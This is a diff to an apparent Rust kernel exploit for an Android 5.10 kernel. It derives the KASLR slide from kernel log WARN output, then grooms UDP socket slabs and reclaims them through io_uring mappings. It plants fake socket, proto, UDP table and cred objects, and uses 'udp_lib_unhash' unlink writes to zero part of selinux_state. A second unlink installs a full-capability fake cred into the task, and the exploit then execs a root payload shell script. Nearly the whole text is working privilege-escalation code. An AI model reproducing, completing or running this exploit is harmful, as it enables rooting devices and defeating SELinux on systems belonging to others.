@@ -36,24 +36,43 @@ const SLAB_OBJS: usize = 26;
 const OBJ_SIZE: usize = 0x4c0;
 const MAP_LEN: usize = 32768;
 
-// Boot 3 fe9a628e-0a02-4e35-b644-6a4633a878b1: KASLR slide 0x22e0200000.
-// Target is modprobe_path+0x80 (inside the 256-byte array, past its NUL), a harmless
+// Static (pre-KASLR) kernel addresses for 5.10.252-ge3ce31dc3774. The live
+// addresses are static + slide, where the slide is derived at runtime from the
+// newest process_preds+0x6c8 WARN x28 register (or an explicit slide argument).
+const STATIC_CTYPE: u64 = 0xffff_ffc0_09ee_1d38;
+// modprobe_path+0x80: inside the 256-byte array past its NUL, a harmless
 // writable block for the mandatory __skb_queue_tail q->prev store.
-const DEFAULT_TARGET: u64 = 0xffff_ffe2_ea91_8810;
-// CFI jump-table entry 22 (live table base + 22*8) -> sk_stream_kill_queues.
-const DEFAULT_CALLBACK: u64 = 0xffff_ffe2_e963_fa48;
-// empty_zero_page (live); [ptr+0xe8] reads as zero for sk_prot->memory_allocated.
-const ZERO_PAGE_PTR: u64 = 0xffff_ffe2_eaaf_d000;
+const STATIC_TARGET: u64 = 0xffff_ffc0_0a71_8810;
+// CFI jump-table entry 22 -> sk_stream_kill_queues (stage 1 callback).
+const STATIC_CALLBACK_LEAK: u64 = 0xffff_ffc0_0943_fa48;
+// CFI jump-table entry 62 -> udp_lib_unhash (stage 2 callback).
+const STATIC_CALLBACK_UNHASH: u64 = 0xffff_ffc0_0943_fb88;
+// empty_zero_page: [ptr+0xe8] reads as zero for sk_prot->memory_allocated.
+const STATIC_ZERO_PAGE: u64 = 0xffff_ffc0_0a8f_d000;
+const STATIC_INIT_NET: u64 = 0xffff_ffc0_0a84_e840;
+const STATIC_SELINUX_STATE: u64 = 0xffff_ffc0_0a95_31d8;
+const STATIC_ROOT_USER: u64 = 0xffff_ffc0_0a71_83f8;
+const STATIC_INIT_GROUPS: u64 = 0xffff_ffc0_0a71_83f0;
+const STATIC_INIT_USER_NS: u64 = 0xffff_ffc0_0a85_1318;
 
-const EXPECTED_BOOT_ID: &str = "fe9a628e-0a02-4e35-b644-6a4633a878b1";
+const KASLR_SLIDE_ALIGN: u64 = 0x20_0000;
+const SLIDE_MAX: u64 = 0x0000_3f00_0000_0000;
 
-// Stage 2: CFI jump-table entry 62 -> udp_lib_unhash. Live addresses for boot 3.
-const CFI_UDP_LIB_UNHASH: u64 = 0xffff_ffe2_e963_fb88;
-const UDP_PROT: u64 = 0xffff_ffe2_eaa4_75b8;
-const INIT_NET: u64 = 0xffff_ffe2_eaa4_e840;
-const INIT_CRED: u64 = 0xffff_ffe2_ea9d_9d28;
 const TASK_REAL_CRED_OFF: u64 = 0x770;
 const TASK_CRED_OFF: u64 = 0x778;
+
+// Tail of the matched stage-1 order-3 block (after 26 * 0x4c0 fake sockets).
+// These fake kernel objects live in the held stage-1 io_uring mapping and stay
+// reachable through its kernel direct-map address for the rest of the run.
+const FAKE_PROTO_OFF: usize = 0x7b80;
+const FAKE_TABLE_OFF: usize = 0x7ce0;
+const FAKE_HS1_PREP_OFF: usize = 0x7d00;
+const FAKE_HS2_PREP_OFF: usize = 0x7d10;
+const FAKE_HS2_FINAL_OFF: usize = 0x7d20;
+const FAKE_TSEC_OFF: usize = 0x7d40;
+const FAKE_CRED_OFF: usize = 0x7d60;
+const CAP_FULL: u64 = 0x0000_01ff_ffff_ffff;
+const FAKE_CRED_USAGE: u32 = 0x4000_0000;
 
 const SYS_SETRESUID: i64 = 147;
 const SYS_SETRESGID: i64 = 149;
@@ -62,6 +81,7 @@ const SYS_GETEUID: i64 = 175;
 const SYS_GETGID: i64 = 176;
 const SYS_GETEGID: i64 = 177;
 const SYS_GETTID: i64 = 178;
+const SYS_EXECVE: i64 = 221;
 
 #[repr(C)]
 #[derive(Clone, Copy)]
@@ -144,6 +164,7 @@ extern "C" {
     fn bind(fd: CInt, addr: *const SockAddrIn, len: CUInt) -> CInt;
     fn getsockname(fd: CInt, addr: *mut SockAddrIn, len: *mut CUInt) -> CInt;
     fn close(fd: CInt) -> CInt;
+    fn fcntl(fd: CInt, cmd: CInt, ...) -> CInt;
     fn ioctl(fd: CInt, req: CULong, ...) -> CInt;
     fn setsockopt(fd: CInt, level: CInt, optname: CInt, val: *const c_void, len: CUInt) -> CInt;
     fn sendto(fd: CInt, buf: *const c_void, len: usize, flags: CInt, addr: *const SockAddrIn, alen: CUInt) -> CSsize;
@@ -258,6 +279,8 @@ struct Shared {
     root_gid_after: AtomicI64,
     root_egid_after: AtomicI64,
     root_tid: AtomicU32,
+    root_exec_ret: AtomicI32,
+    root_exec_errno: AtomicI32,
 }
 
 fn worker_simple(sh: Arc<Shared>, cpu: usize) {
@@ -421,7 +444,7 @@ fn put_u64(t: &mut [u8], off: usize, v: u64) {
     t[off..off + 8].copy_from_slice(&v.to_le_bytes());
 }
 
-fn build_fake_sock(target: u64, callback: u64, mode: u64) -> [u8; OBJ_SIZE] {
+fn build_fake_sock(target: u64, callback: u64, mode: u64, zero_page: u64) -> [u8; OBJ_SIZE] {
     let mut t = [0u8; OBJ_SIZE];
     put_u32(&mut t, 0x80, 0x7fff_ffff); // skc_refcnt
     put_u64(&mut t, 0x2b8, callback);   // sk_data_ready
@@ -438,12 +461,12 @@ fn build_fake_sock(target: u64, callback: u64, mode: u64) -> [u8; OBJ_SIZE] {
         1 => {
             // CFI entry 22 sk_stream_kill_queues: queue heads zero => write-queue
             // WARN at sk_stream_kill_queues+0x1f8 dumps x19=sk and x21/x22=current.
-            put_u64(&mut t, 0x28, ZERO_PAGE_PTR); // sk_prot: [prot+0xe8]==0 skips reclaim
-            put_u64(&mut t, 0xd8, target);        // sk_receive_queue.prev -> harmless store
-            put_u32(&mut t, 0xe8, 0);             // sk_rmem_alloc
-            put_u32(&mut t, 0x100, 0x7fff_ffff);  // sk_forward_alloc > skb truesize
-            put_u32(&mut t, 0x10c, 0x7fff_ffff);  // sk_rcvbuf
-            put_u32(&mut t, 0x148, 0);            // sk_wmem_queued
+            put_u64(&mut t, 0x28, zero_page);    // sk_prot: [prot+0xe8]==0 skips reclaim
+            put_u64(&mut t, 0xd8, target);       // sk_receive_queue.prev -> harmless store
+            put_u32(&mut t, 0xe8, 0);            // sk_rmem_alloc
+            put_u32(&mut t, 0x100, 0x7fff_ffff); // sk_forward_alloc > skb truesize
+            put_u32(&mut t, 0x10c, 0x7fff_ffff); // sk_rcvbuf
+            put_u32(&mut t, 0x148, 0);           // sk_wmem_queued
             // sk_flags@0x60 zero (not SOCK_DEAD); sk_write_queue.next@0x168 zero.
         }
         _ => {}
@@ -451,24 +474,108 @@ fn build_fake_sock(target: u64, callback: u64, mode: u64) -> [u8; OBJ_SIZE] {
     t
 }
 
-fn build_fake_sock_stage2(target: u64, task: u64) -> [u8; OBJ_SIZE] {
+struct Stage2Ctx {
+    callback: u64,
+    fake_proto: u64,
+    init_net: u64,
+    target: u64,
+}
+
+fn build_stage2_common(ctx: &Stage2Ctx) -> [u8; OBJ_SIZE] {
     let mut t = [0u8; OBJ_SIZE];
-    put_u32(&mut t, 0x80, 0x7fff_ffff);          // skc_refcnt (avoids refcount WARN/saturation)
-    put_u64(&mut t, 0x2b8, CFI_UDP_LIB_UNHASH);  // sk_data_ready -> udp_lib_unhash
-    put_u64(&mut t, 0x28, UDP_PROT);             // sk_prot -> udp_prot (h.udp_table @0x158)
-    put_u64(&mut t, 0x30, INIT_NET);             // skc_net -> init_net (hash_mix @0x140, prot inuse @0x178)
-    put_u64(&mut t, 0x68, INIT_CRED);            // skc_node.next
-    put_u64(&mut t, 0x70, task + TASK_REAL_CRED_OFF); // skc_node.pprev -> task->real_cred
-    put_u64(&mut t, 0x18, INIT_CRED);            // skc_portaddr_node.next
-    put_u64(&mut t, 0x20, task + TASK_CRED_OFF); // skc_portaddr_node.pprev -> task->cred
-    // 0x8/0xa (udp_port_hash/udp_portaddr_hash) stay 0 -> valid hash slots.
-    put_u64(&mut t, 0xd8, target);               // sk_receive_queue.prev -> harmless store
-    put_u32(&mut t, 0xe8, 0);                    // sk_rmem_alloc
-    put_u32(&mut t, 0x100, 0x7fff_ffff);         // sk_forward_alloc
-    put_u32(&mut t, 0x10c, 0x7fff_ffff);         // sk_rcvbuf
-    put_u32(&mut t, 0x148, 0);                   // sk_wmem_queued
-    // sk_reuseport_cb@0x2e0 == 0 skips reuseport_detach_sock; sk_flags@0x60 == 0 (not SOCK_DEAD).
+    put_u32(&mut t, 0x80, 0x7fff_ffff);  // skc_refcnt
+    put_u64(&mut t, 0x2b8, ctx.callback); // sk_data_ready -> udp_lib_unhash (CFI entry 62)
+    put_u64(&mut t, 0x28, ctx.fake_proto); // sk_prot -> fake proto in held stage-1 block
+    put_u64(&mut t, 0x30, ctx.init_net);   // skc_net -> init_net (hash_mix @0x140)
+    put_u64(&mut t, 0xd8, ctx.target);     // sk_receive_queue.prev -> harmless store
+    put_u32(&mut t, 0xe8, 0);              // sk_rmem_alloc
+    put_u32(&mut t, 0x100, 0x7fff_ffff);   // sk_forward_alloc
+    put_u32(&mut t, 0x10c, 0x7fff_ffff);   // sk_rcvbuf
+    put_u32(&mut t, 0x148, 0);             // sk_wmem_queued
+    // sk_reuseport_cb@0x2e0 == 0 skips reuseport_detach_sock; sk_flags@0x60 == 0.
     t
+}
+
+fn build_fake_sock_stage2_prep(ctx: &Stage2Ctx, selinux_state: u64) -> [u8; OBJ_SIZE] {
+    let mut t = build_stage2_common(ctx);
+    // Primary hlist unlink: *pprev = next (NULL) => zero 8 bytes at selinux_state+4,
+    // clearing the qspinlock word the final callback needs at selinux_state+4..+7.
+    put_u64(&mut t, 0x70, selinux_state + 4); // skc_node.pprev
+    put_u64(&mut t, 0x68, 0);                 // skc_node.next
+    put_u64(&mut t, 0x20, 0);                 // skc_portaddr_node.pprev == 0 -> skip 2nd unlink
+    put_u64(&mut t, 0x18, 0);                 // skc_portaddr_node.next
+    t
+}
+
+fn build_fake_sock_stage2_final(ctx: &Stage2Ctx, task: u64, fake_cred: u64) -> [u8; OBJ_SIZE] {
+    let mut t = build_stage2_common(ctx);
+    // Primary unlink installs task->real_cred = fake_cred and writes task+0x770
+    // into fake_cred+8; secondary unlink installs task->cred = fake_cred and
+    // writes task+0x778 into fake_cred+8 (both overwritten by setres*id).
+    put_u64(&mut t, 0x70, task + TASK_REAL_CRED_OFF);
+    put_u64(&mut t, 0x68, fake_cred);
+    put_u64(&mut t, 0x20, task + TASK_CRED_OFF);
+    put_u64(&mut t, 0x18, fake_cred);
+    t
+}
+
+// Populate the unused tail of the matched stage-1 order-3 block with the fake
+// proto/table/hslots/tsec/cred. The block is reachable both through this user
+// mapping and through its kernel direct-map alias (block_va + offset).
+fn init_tail(base: *mut u8, _fake_proto_va: u64, fake_table_va: u64,
+             hs1_prep_va: u64, hs2_prep_va: u64, _hs2_final_va: u64,
+             fake_tsec_va: u64, _fake_cred_va: u64,
+             root_user_va: u64, init_user_ns_va: u64, init_groups_va: u64) {
+    unsafe { std::ptr::write_bytes(base.add(FAKE_PROTO_OFF), 0, MAP_LEN - FAKE_PROTO_OFF); }
+    let t = unsafe { std::slice::from_raw_parts_mut(base, MAP_LEN) };
+    // struct proto: inuse_idx @0xc0 = 0, h.udp_table @0x158 = fake table.
+    put_u32(t, FAKE_PROTO_OFF + 0xc0, 0);
+    put_u64(t, FAKE_PROTO_OFF + 0x158, fake_table_va);
+    // struct udp_table: prep-phase pointers; switch_fake_table_final rewrites.
+    put_u64(t, FAKE_TABLE_OFF, hs1_prep_va);
+    put_u64(t, FAKE_TABLE_OFF + 8, hs2_prep_va);
+    put_u32(t, FAKE_TABLE_OFF + 0x10, 0); // mask = 0 => both hash indexes are 0
+    put_u32(t, FAKE_TABLE_OFF + 0x14, 0);
+    // struct udp_hslot (head@0, count@8, lock@0xc); count starts at 1, lock 0.
+    for off in [FAKE_HS1_PREP_OFF, FAKE_HS2_PREP_OFF, FAKE_HS2_FINAL_OFF] {
+        put_u64(t, off, 0);
+        put_u32(t, off + 8, 1);
+        put_u32(t, off + 0xc, 0);
+    }
+    // struct task_security_struct: osid = sid = SECINITSID_KERNEL (1).
+    for k in 0..6 {
+        put_u32(t, FAKE_TSEC_OFF + k * 4, if k < 2 { 1 } else { 0 });
+    }
+    // struct cred: usage, ids (zero except whatever unlink garbles at +8),
+    // capability sets, security pointer, user, user_ns, group_info.
+    let c = FAKE_CRED_OFF;
+    put_u32(t, c, FAKE_CRED_USAGE);
+    put_u64(t, c + 0x28, 0);        // cap_inheritable (same as init_cred)
+    put_u64(t, c + 0x30, CAP_FULL); // cap_permitted
+    put_u64(t, c + 0x38, CAP_FULL); // cap_effective
+    put_u64(t, c + 0x40, CAP_FULL); // cap_bset
+    put_u64(t, c + 0x48, 0);        // cap_ambient
+    put_u64(t, c + 0x78, fake_tsec_va);
+    put_u64(t, c + 0x80, root_user_va);
+    put_u64(t, c + 0x88, init_user_ns_va);
+    put_u64(t, c + 0x90, init_groups_va);
+    std::sync::atomic::fence(Ordering::SeqCst);
+}
+
+// Rewrite the fake table from the prep layout to the final layout: primary
+// hslot = selinux_state-8 so count = selinux_state+0 (0x01010001) and lock =
+// selinux_state+4 (zeroed by the prep callback); secondary = fake hslot.
+fn switch_fake_table_final(base: *mut u8, selinux_state_va: u64, hs2_final_va: u64) {
+    let t = unsafe { std::slice::from_raw_parts_mut(base, MAP_LEN) };
+    put_u64(t, FAKE_HS2_FINAL_OFF, 0);
+    put_u32(t, FAKE_HS2_FINAL_OFF + 8, 1);
+    put_u32(t, FAKE_HS2_FINAL_OFF + 0xc, 0);
+    std::sync::atomic::fence(Ordering::SeqCst);
+    put_u64(t, FAKE_TABLE_OFF, selinux_state_va.wrapping_sub(8));
+    put_u64(t, FAKE_TABLE_OFF + 8, hs2_final_va);
+    put_u32(t, FAKE_TABLE_OFF + 0x10, 0);
+    put_u32(t, FAKE_TABLE_OFF + 0x14, 0);
+    std::sync::atomic::fence(Ordering::SeqCst);
 }
 
 fn fill_slots(base: *mut u8, len: usize, tmpl: &[u8; OBJ_SIZE]) {
@@ -526,6 +633,77 @@ fn rd_boot_id() -> String {
 
 fn valid_task_ptr(t: u64) -> bool {
     t >= 0xffff_ff80_0000_0000 && t < 0xffff_ffc0_0000_0000 && (t & 0x3f) == 0
+}
+
+fn valid_direct_ptr(p: u64) -> bool {
+    p >= 0xffff_ff80_0000_0000 && p < 0xffff_ffc0_0000_0000
+}
+
+fn parse_hex_u64(s: &str) -> Option<u64> {
+    let t = s.trim();
+    let t = t.strip_prefix("0x").or_else(|| t.strip_prefix("0X")).unwrap_or(t);
+    u64::from_str_radix(t, 16).ok()
+}
+
+fn validate_slide(slide: u64) -> Option<u64> {
+    if slide == 0 || (slide & (KASLR_SLIDE_ALIGN - 1)) != 0 || slide > SLIDE_MAX {
+        return None;
+    }
+    let live_ctype = STATIC_CTYPE.checked_add(slide)?;
+    if live_ctype < 0xffff_ffc0_0000_0000 {
+        return None;
+    }
+    Some(slide)
+}
+
+// Parse the KASLR slide from the newest helper-generated process_preds+0x6c8
+// WARN in the kernel log: x28 holds live _ctype, so slide = x28 - STATIC_CTYPE.
+fn parse_kslide_from_logcat() -> Result<Option<u64>, i32> {
+    let out = std::process::Command::new("/system/bin/logcat")
+        .args(["-b", "kernel", "-d"])
+        .output()
+        .map_err(|e| e.raw_os_error().unwrap_or(-1))?;
+    if !out.status.success() {
+        return Err(out.status.code().unwrap_or(-2));
+    }
+    let text = String::from_utf8_lossy(&out.stdout);
+    let mut last: Option<u64> = None;
+    let mut in_block = false;
+    let mut has_preds = false;
+    let mut has_comm = false;
+    let mut x28 = 0u64;
+    for line in text.lines() {
+        if line.contains("WARNING: CPU:") {
+            if in_block && has_preds && has_comm && x28 != 0 {
+                last = Some(x28);
+            }
+            in_block = true;
+            has_preds = line.contains("process_preds+0x6c8");
+            has_comm = line.contains("Comm: cve98276_filter");
+            x28 = 0;
+            continue;
+        }
+        if !in_block {
+            continue;
+        }
+        if line.contains("---[ end trace") {
+            if has_preds && has_comm && x28 != 0 {
+                last = Some(x28);
+            }
+            in_block = false;
+            continue;
+        }
+        if line.contains("Comm: cve98276_filter") {
+            has_comm = true;
+        }
+        if let Some(v) = parse_reg(line, "x28:") {
+            x28 = v;
+        }
+    }
+    if in_block && has_preds && has_comm && x28 != 0 {
+        last = Some(x28);
+    }
+    Ok(last)
 }
 
 fn parse_reg(line: &str, name: &str) -> Option<u64> {
@@ -586,32 +764,85 @@ fn parse_warn_for_pid(pid: u32) -> Result<Option<(u64, u64, u64)>, i32> {
     Ok(last)
 }
 
+fn valid_boot_id(s: &str) -> bool {
+    let b = s.as_bytes();
+    if b.len() != 36 {
+        return false;
+    }
+    for (i, c) in b.iter().enumerate() {
+        if i == 8 || i == 13 || i == 18 || i == 23 {
+            if *c != b'-' {
+                return false;
+            }
+        } else if !c.is_ascii_hexdigit() {
+            return false;
+        }
+    }
+    true
+}
+
+// Target/callback overrides: absent, "auto", "derived" or 0 mean derive from
+// the runtime KASLR slide. Any other token is parsed as hex.
+fn parse_opt_addr(arg: Option<&String>) -> Option<u64> {
+    let s = arg?.trim();
+    if s.is_empty()
+        || s.eq_ignore_ascii_case("auto")
+        || s.eq_ignore_ascii_case("derived")
+    {
+        return None;
+    }
+    match parse_hex_u64(s) {
+        Some(0) | None => None,
+        Some(v) => Some(v),
+    }
+}
+
+fn mismatch_slot_and_map(mismatches: &[Mismatch]) -> Option<(u8, usize)> {
+    let first = mismatches.first()?;
+    let map_id = first.map_id;
+    let slot = first.off / OBJ_SIZE;
+    if mismatches
+        .iter()
+        .any(|m| m.map_id != map_id || m.off / OBJ_SIZE != slot)
+    {
+        return None;
+    }
+    Some((map_id, slot))
+}
+
+fn has_field_cleared(mismatches: &[Mismatch], field: usize) -> bool {
+    mismatches
+        .iter()
+        .any(|m| m.off % OBJ_SIZE == field && m.got == 0 && m.exp != 0)
+}
+
 fn try_detect_root(sh: &Shared) {
     if !sh.stage2_armed.load(Ordering::Acquire) || sh.root_done.load(Ordering::Acquire) {
         return;
     }
-    let uid = unsafe { syscall(SYS_GETUID) } as i32;
-    let euid = unsafe { syscall(SYS_GETEUID) } as i32;
+    let uid = unsafe { syscall(SYS_GETUID) };
+    let euid = unsafe { syscall(SYS_GETEUID) };
     if uid != 0 && euid != 0 {
         return;
     }
     if sh.root_flag.swap(true, Ordering::AcqRel) {
         return;
     }
-    // The callback ran in this CPU5 worker thread and replaced its cred pointers
-    // with init_cred. Do not print from this thread: after the swap its SELinux SID
-    // is u:r:kernel:s0 and writes to the adbd-owned stdout socket are denied, which
-    // would make Rust's println! panic (and panic=abort kills the process).
+    // The final callback ran in this CPU5 worker thread and installed the fake
+    // cred into task->real_cred / task->cred. Do not allocate or print here:
+    // the thread is about to exec, and stdout may be unusable mid-swap.
     let tid = unsafe { syscall(SYS_GETTID) } as i32;
     let gid = unsafe { syscall(SYS_GETGID) } as i32;
     let egid = unsafe { syscall(SYS_GETEGID) } as i32;
     sh.root_tid.store(tid as u32, Ordering::Relaxed);
-    sh.root_uid_before.store(uid as i64, Ordering::Relaxed);
-    sh.root_euid_before.store(euid as i64, Ordering::Relaxed);
+    sh.root_uid_before.store(uid, Ordering::Relaxed);
+    sh.root_euid_before.store(euid, Ordering::Relaxed);
     sh.root_gid_before.store(gid as i64, Ordering::Relaxed);
     sh.root_egid_before.store(egid as i64, Ordering::Relaxed);
 
-    // Raw per-thread credential normalization: setresgid(0,0,0), setresuid(0,0,0).
+    // Raw per-thread credential normalization: the hlist unlink garbles
+    // gid/suid in the fake cred; setresgid/setresuid rewrite all ids using the
+    // fake cred's effective capability set.
     let rg = unsafe { syscall(SYS_SETRESGID, 0i64, 0i64, 0i64) } as i32;
     let rg_err = if rg < 0 { errno() } else { 0 };
     let ru = unsafe { syscall(SYS_SETRESUID, 0i64, 0i64, 0i64) } as i32;
@@ -630,8 +861,31 @@ fn try_detect_root(sh: &Shared) {
     sh.root_gid_after.store(gid2 as i64, Ordering::Relaxed);
     sh.root_egid_after.store(egid2 as i64, Ordering::Relaxed);
 
-    // The main thread reads /proc/self/task/<root_tid>/{status,attr/current} after
-    // root_done; this worker must not touch /proc after its SID becomes kernel.
+    // Replace this whole process with /system/bin/sh running the Cranberry
+    // payload bridge (which prints identity/caps/SELinux, runs session.sh and
+    // prints SESSION_RC/DONE). The io_uring fds are not CLOEXEC, so the matched
+    // stage-1 held block (fake cred/proto/table) stays allocated across exec.
+    let path = b"/system/bin/sh\0";
+    let arg0 = b"/system/bin/sh\0";
+    let arg1 = b"/data/local/tmp/cranberry_payload.sh\0";
+    let env1 = b"PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/bin:/vendor/bin:/vendor/xbin:/data/local/tmp\0";
+    let env2 = b"HOME=/data/local/tmp\0";
+    let env3 = b"ANDROID_ROOT=/system\0";
+    let env4 = b"ANDROID_DATA=/data\0";
+    let env5 = b"TMPDIR=/data/local/tmp\0";
+    let argv: [*const u8; 3] = [arg0.as_ptr(), arg1.as_ptr(), std::ptr::null()];
+    let envp: [*const u8; 6] = [
+        env1.as_ptr(), env2.as_ptr(), env3.as_ptr(), env4.as_ptr(), env5.as_ptr(), std::ptr::null(),
+    ];
+    let ret = unsafe {
+        syscall(SYS_EXECVE,
+            path.as_ptr() as *const c_void,
+            argv.as_ptr(),
+            envp.as_ptr()) as i32
+    };
+    let exec_err = if ret < 0 { errno() } else { 0 };
+    sh.root_exec_ret.store(ret, Ordering::Relaxed);
+    sh.root_exec_errno.store(exec_err, Ordering::Relaxed);
     sh.root_done.store(true, Ordering::Release);
 }
 
@@ -667,32 +921,85 @@ fn main() {
     let lead2_ns: i64 = args.get(7).and_then(|s| s.parse().ok()).unwrap_or(5000);
     let extra_ns: i64 = args.get(8).and_then(|s| s.parse().ok()).unwrap_or(50000);
     let slabs: usize = args.get(9).and_then(|s| s.parse().ok()).unwrap_or(128);
-    let first_t: usize = args.get(10).and_then(|s| s.parse().ok()).unwrap_or(2);
-    let target: u64 = match args.get(11) {
-        Some(s) => u64::from_str_radix(s.trim_start_matches("0x"), 16).unwrap_or(DEFAULT_TARGET),
-        None => DEFAULT_TARGET,
-    };
-    let callback: u64 = match args.get(12) {
-        Some(s) => u64::from_str_radix(s.trim_start_matches("0x"), 16).unwrap_or(DEFAULT_CALLBACK),
-        None => DEFAULT_CALLBACK,
-    };
+    let first_t: usize = args.get(10).and_then(|s| s.parse().ok()).unwrap_or(1);
+    let target_override = parse_opt_addr(args.get(11));
+    let callback_override = parse_opt_addr(args.get(12));
     let mode: u64 = args.get(13).and_then(|s| s.parse().ok()).unwrap_or(1);
     let warm: u64 = args.get(14).and_then(|s| s.parse().ok()).unwrap_or(0);
     let rounds: usize = args.get(15).and_then(|s| s.parse().ok()).unwrap_or(8);
     let adapt: u64 = args.get(16).and_then(|s| s.parse().ok()).unwrap_or(1);
     let adapt_win: usize = args.get(17).and_then(|s| s.parse().ok()).unwrap_or(5);
+    let explicit_slide = args.get(18).and_then(|s| parse_hex_u64(s)).filter(|v| *v != 0);
 
     let boot_id = rd_boot_id();
-    let boot_ok = boot_id == EXPECTED_BOOT_ID;
-    println!("BOOT_ID actual={} expected={} match={} elapsed_ms={}", boot_id, EXPECTED_BOOT_ID, boot_ok, elapsed_ms(start_cyc));
-    if !boot_ok {
-        println!("ABORT boot_id mismatch; live addresses are boot-specific");
+    println!("BOOT_ID actual={} valid={} elapsed_ms={}", boot_id, valid_boot_id(&boot_id), elapsed_ms(start_cyc));
+    if !valid_boot_id(&boot_id) {
+        println!("ABORT could not read a valid live boot id from /proc/sys/kernel/random/boot_id");
         return;
     }
 
-    println!("RECLAIM start max_attempts={} D_ns={} stagger_ns={} Tclose_ns={} calls={} lead1_ns={} lead2_ns={} extra_ns={} slabs={} first_t={} target={:#x} callback={:#x} mode={} warm={} rounds={} adapt={} adapt_win={} cntfrq={} enforce_before={} elapsed_ms={}",
+    let log_slide = match parse_kslide_from_logcat() {
+        Ok(Some(x28)) => {
+            let s = x28.wrapping_sub(STATIC_CTYPE);
+            let ok = validate_slide(s);
+            println!("KASLR_LOGCAT x28={:#x} static_ctype={:#x} slide={:#x} valid={}", x28, STATIC_CTYPE, s, ok.is_some());
+            ok
+        }
+        Ok(None) => {
+            println!("KASLR_LOGCAT no matching process_preds+0x6c8 cve98276_filter WARN found");
+            None
+        }
+        Err(e) => {
+            println!("KASLR_LOGCAT_ERR errno={}", e);
+            None
+        }
+    };
+    let (slide, kaslr_source) = match (explicit_slide, log_slide) {
+        (Some(s), Some(l)) => {
+            if validate_slide(s).is_none() || s != l {
+                println!("ABORT explicit slide {:#x} disagrees with logcat slide {:#x}", s, l);
+                return;
+            }
+            (s, "explicit+logcat")
+        }
+        (Some(s), None) => match validate_slide(s) {
+            Some(v) => (v, "explicit"),
+            None => {
+                println!("ABORT explicit slide {:#x} is invalid", s);
+                return;
+            }
+        },
+        (None, Some(l)) => (l, "logcat"),
+        (None, None) => {
+            println!("ABORT no valid cve98276_filterprobe2 WARN x28 in kernel log and no explicit slide");
+            return;
+        }
+    };
+    let target = target_override.unwrap_or_else(|| STATIC_TARGET.wrapping_add(slide));
+    let callback = callback_override.unwrap_or_else(|| STATIC_CALLBACK_LEAK.wrapping_add(slide));
+    let cb_unhash = STATIC_CALLBACK_UNHASH.wrapping_add(slide);
+    let zero_page = STATIC_ZERO_PAGE.wrapping_add(slide);
+    let init_net = STATIC_INIT_NET.wrapping_add(slide);
+    let selinux_state = STATIC_SELINUX_STATE.wrapping_add(slide);
+    let root_user = STATIC_ROOT_USER.wrapping_add(slide);
+    let init_groups = STATIC_INIT_GROUPS.wrapping_add(slide);
+    let init_user_ns = STATIC_INIT_USER_NS.wrapping_add(slide);
+    if selinux_state < 0xffff_ffc0_0000_0000
+        || root_user < 0xffff_ffc0_0000_0000
+        || init_groups < 0xffff_ffc0_0000_0000
+        || init_user_ns < 0xffff_ffc0_0000_0000
+        || init_net < 0xffff_ffc0_0000_0000
+        || cb_unhash < 0xffff_ffc0_0000_0000
+    {
+        println!("ABORT derived live addresses are outside the kernel image range (slide={:#x})", slide);
+        return;
+    }
+    println!("KASLR slide={:#x} source={} target={:#x} callback_stage1={:#x} callback_unhash={:#x} zero_page={:#x} init_net={:#x} selinux_state={:#x} root_user={:#x} init_groups={:#x} init_user_ns={:#x} elapsed_ms={}",
+        slide, kaslr_source, target, callback, cb_unhash, zero_page, init_net, selinux_state, root_user, init_groups, init_user_ns, elapsed_ms(start_cyc));
+
+    println!("RECLAIM start max_attempts={} D_ns={} stagger_ns={} Tclose_ns={} calls={} lead1_ns={} lead2_ns={} extra_ns={} slabs={} first_t={} target={:#x} callback={:#x} mode={} warm={} rounds={} adapt={} adapt_win={} cntfrq={} enforce_before={} boot_id={} elapsed_ms={}",
         max_attempts, d_ns, stagger_ns, tclose_ns, calls, lead1_ns, lead2_ns, extra_ns,
-        slabs, first_t, target, callback, mode, warm, rounds, adapt, adapt_win, cntfrq(), read_enforce(), elapsed_ms(start_cyc));
+        slabs, first_t, target, callback, mode, warm, rounds, adapt, adapt_win, cntfrq(), read_enforce(), boot_id, elapsed_ms(start_cyc));
 
     if slabs < 16 {
         println!("ABORT slabs too small");
@@ -753,6 +1060,8 @@ fn main() {
         root_gid_after: AtomicI64::new(-1),
         root_egid_after: AtomicI64::new(-1),
         root_tid: AtomicU32::new(0),
+        root_exec_ret: AtomicI32::new(-999),
+        root_exec_errno: AtomicI32::new(0),
     });
 
     // ---- Groom UDP slabs on CPU0 (multi-round) ----
@@ -772,6 +1081,12 @@ fn main() {
     let mut d_hist: Vec<i64> = Vec::new();
     let mut first_round = true;
     let mut rounds_done = 0usize;
+    let mut stage2_block_user: *mut u8 = std::ptr::null_mut();
+    let mut stage2_block_va = 0u64;
+    let mut stage2_prep_tmpl = [0u8; OBJ_SIZE];
+    let mut stage2_final_tmpl = [0u8; OBJ_SIZE];
+    // 0 = prep callback pending, 1 = final callback pending, 2 = final fired.
+    let mut stage2_phase = 0u8;
 
     'rounds: for round in 0..rounds.max(1) {
         if att_global >= max_attempts { break; }
@@ -821,9 +1136,11 @@ fn main() {
             att_global += 1;
             round_att += 1;
             let tmpl = if stage == 1 {
-                build_fake_sock(target, callback, mode)
+                build_fake_sock(target, callback, mode, zero_page)
+            } else if stage2_phase == 0 {
+                stage2_prep_tmpl
             } else {
-                build_fake_sock_stage2(target, task_ptr)
+                stage2_final_tmpl
             };
             let idx = t * SLAB_OBJS;
             let fd = batch[idx];
@@ -936,6 +1253,16 @@ fn main() {
             sh.send_port.store(PORT, Ordering::Relaxed);
             sh.send_target.store(send_target, Ordering::Relaxed);
             sh.done2.store(0, Ordering::Relaxed);
+            if stage == 2 && stage2_phase == 1 {
+                // Fresh final layout and reset secondary hslot count=1/lock=0
+                // before every final attempt. No callback is in flight here:
+                // the previous attempt's send and callback already returned.
+                switch_fake_table_final(
+                    stage2_block_user,
+                    selinux_state,
+                    stage2_block_va + (FAKE_HS2_FINAL_OFF as u64),
+                );
+            }
             sh.send_epoch.fetch_add(1, Ordering::Release);
             spin_until(close_target);
 
@@ -945,6 +1272,12 @@ fn main() {
 
             let setup_t0 = rd_cycles();
             let (ufd, _params) = setup_uring(512);
+            if ufd >= 0 {
+                // Clear FD_CLOEXEC (F_SETFD=2, FD_CLOEXEC=1) so the held
+                // io_uring file survives execve into the payload. The matched
+                // stage-1 block holds the fake cred/proto/table.
+                unsafe { fcntl(ufd, 2, 0); }
+            }
             let setup_t1 = rd_cycles();
             let mut rings: *mut u8 = std::ptr::null_mut();
             let mut sqes: *mut u8 = std::ptr::null_mut();
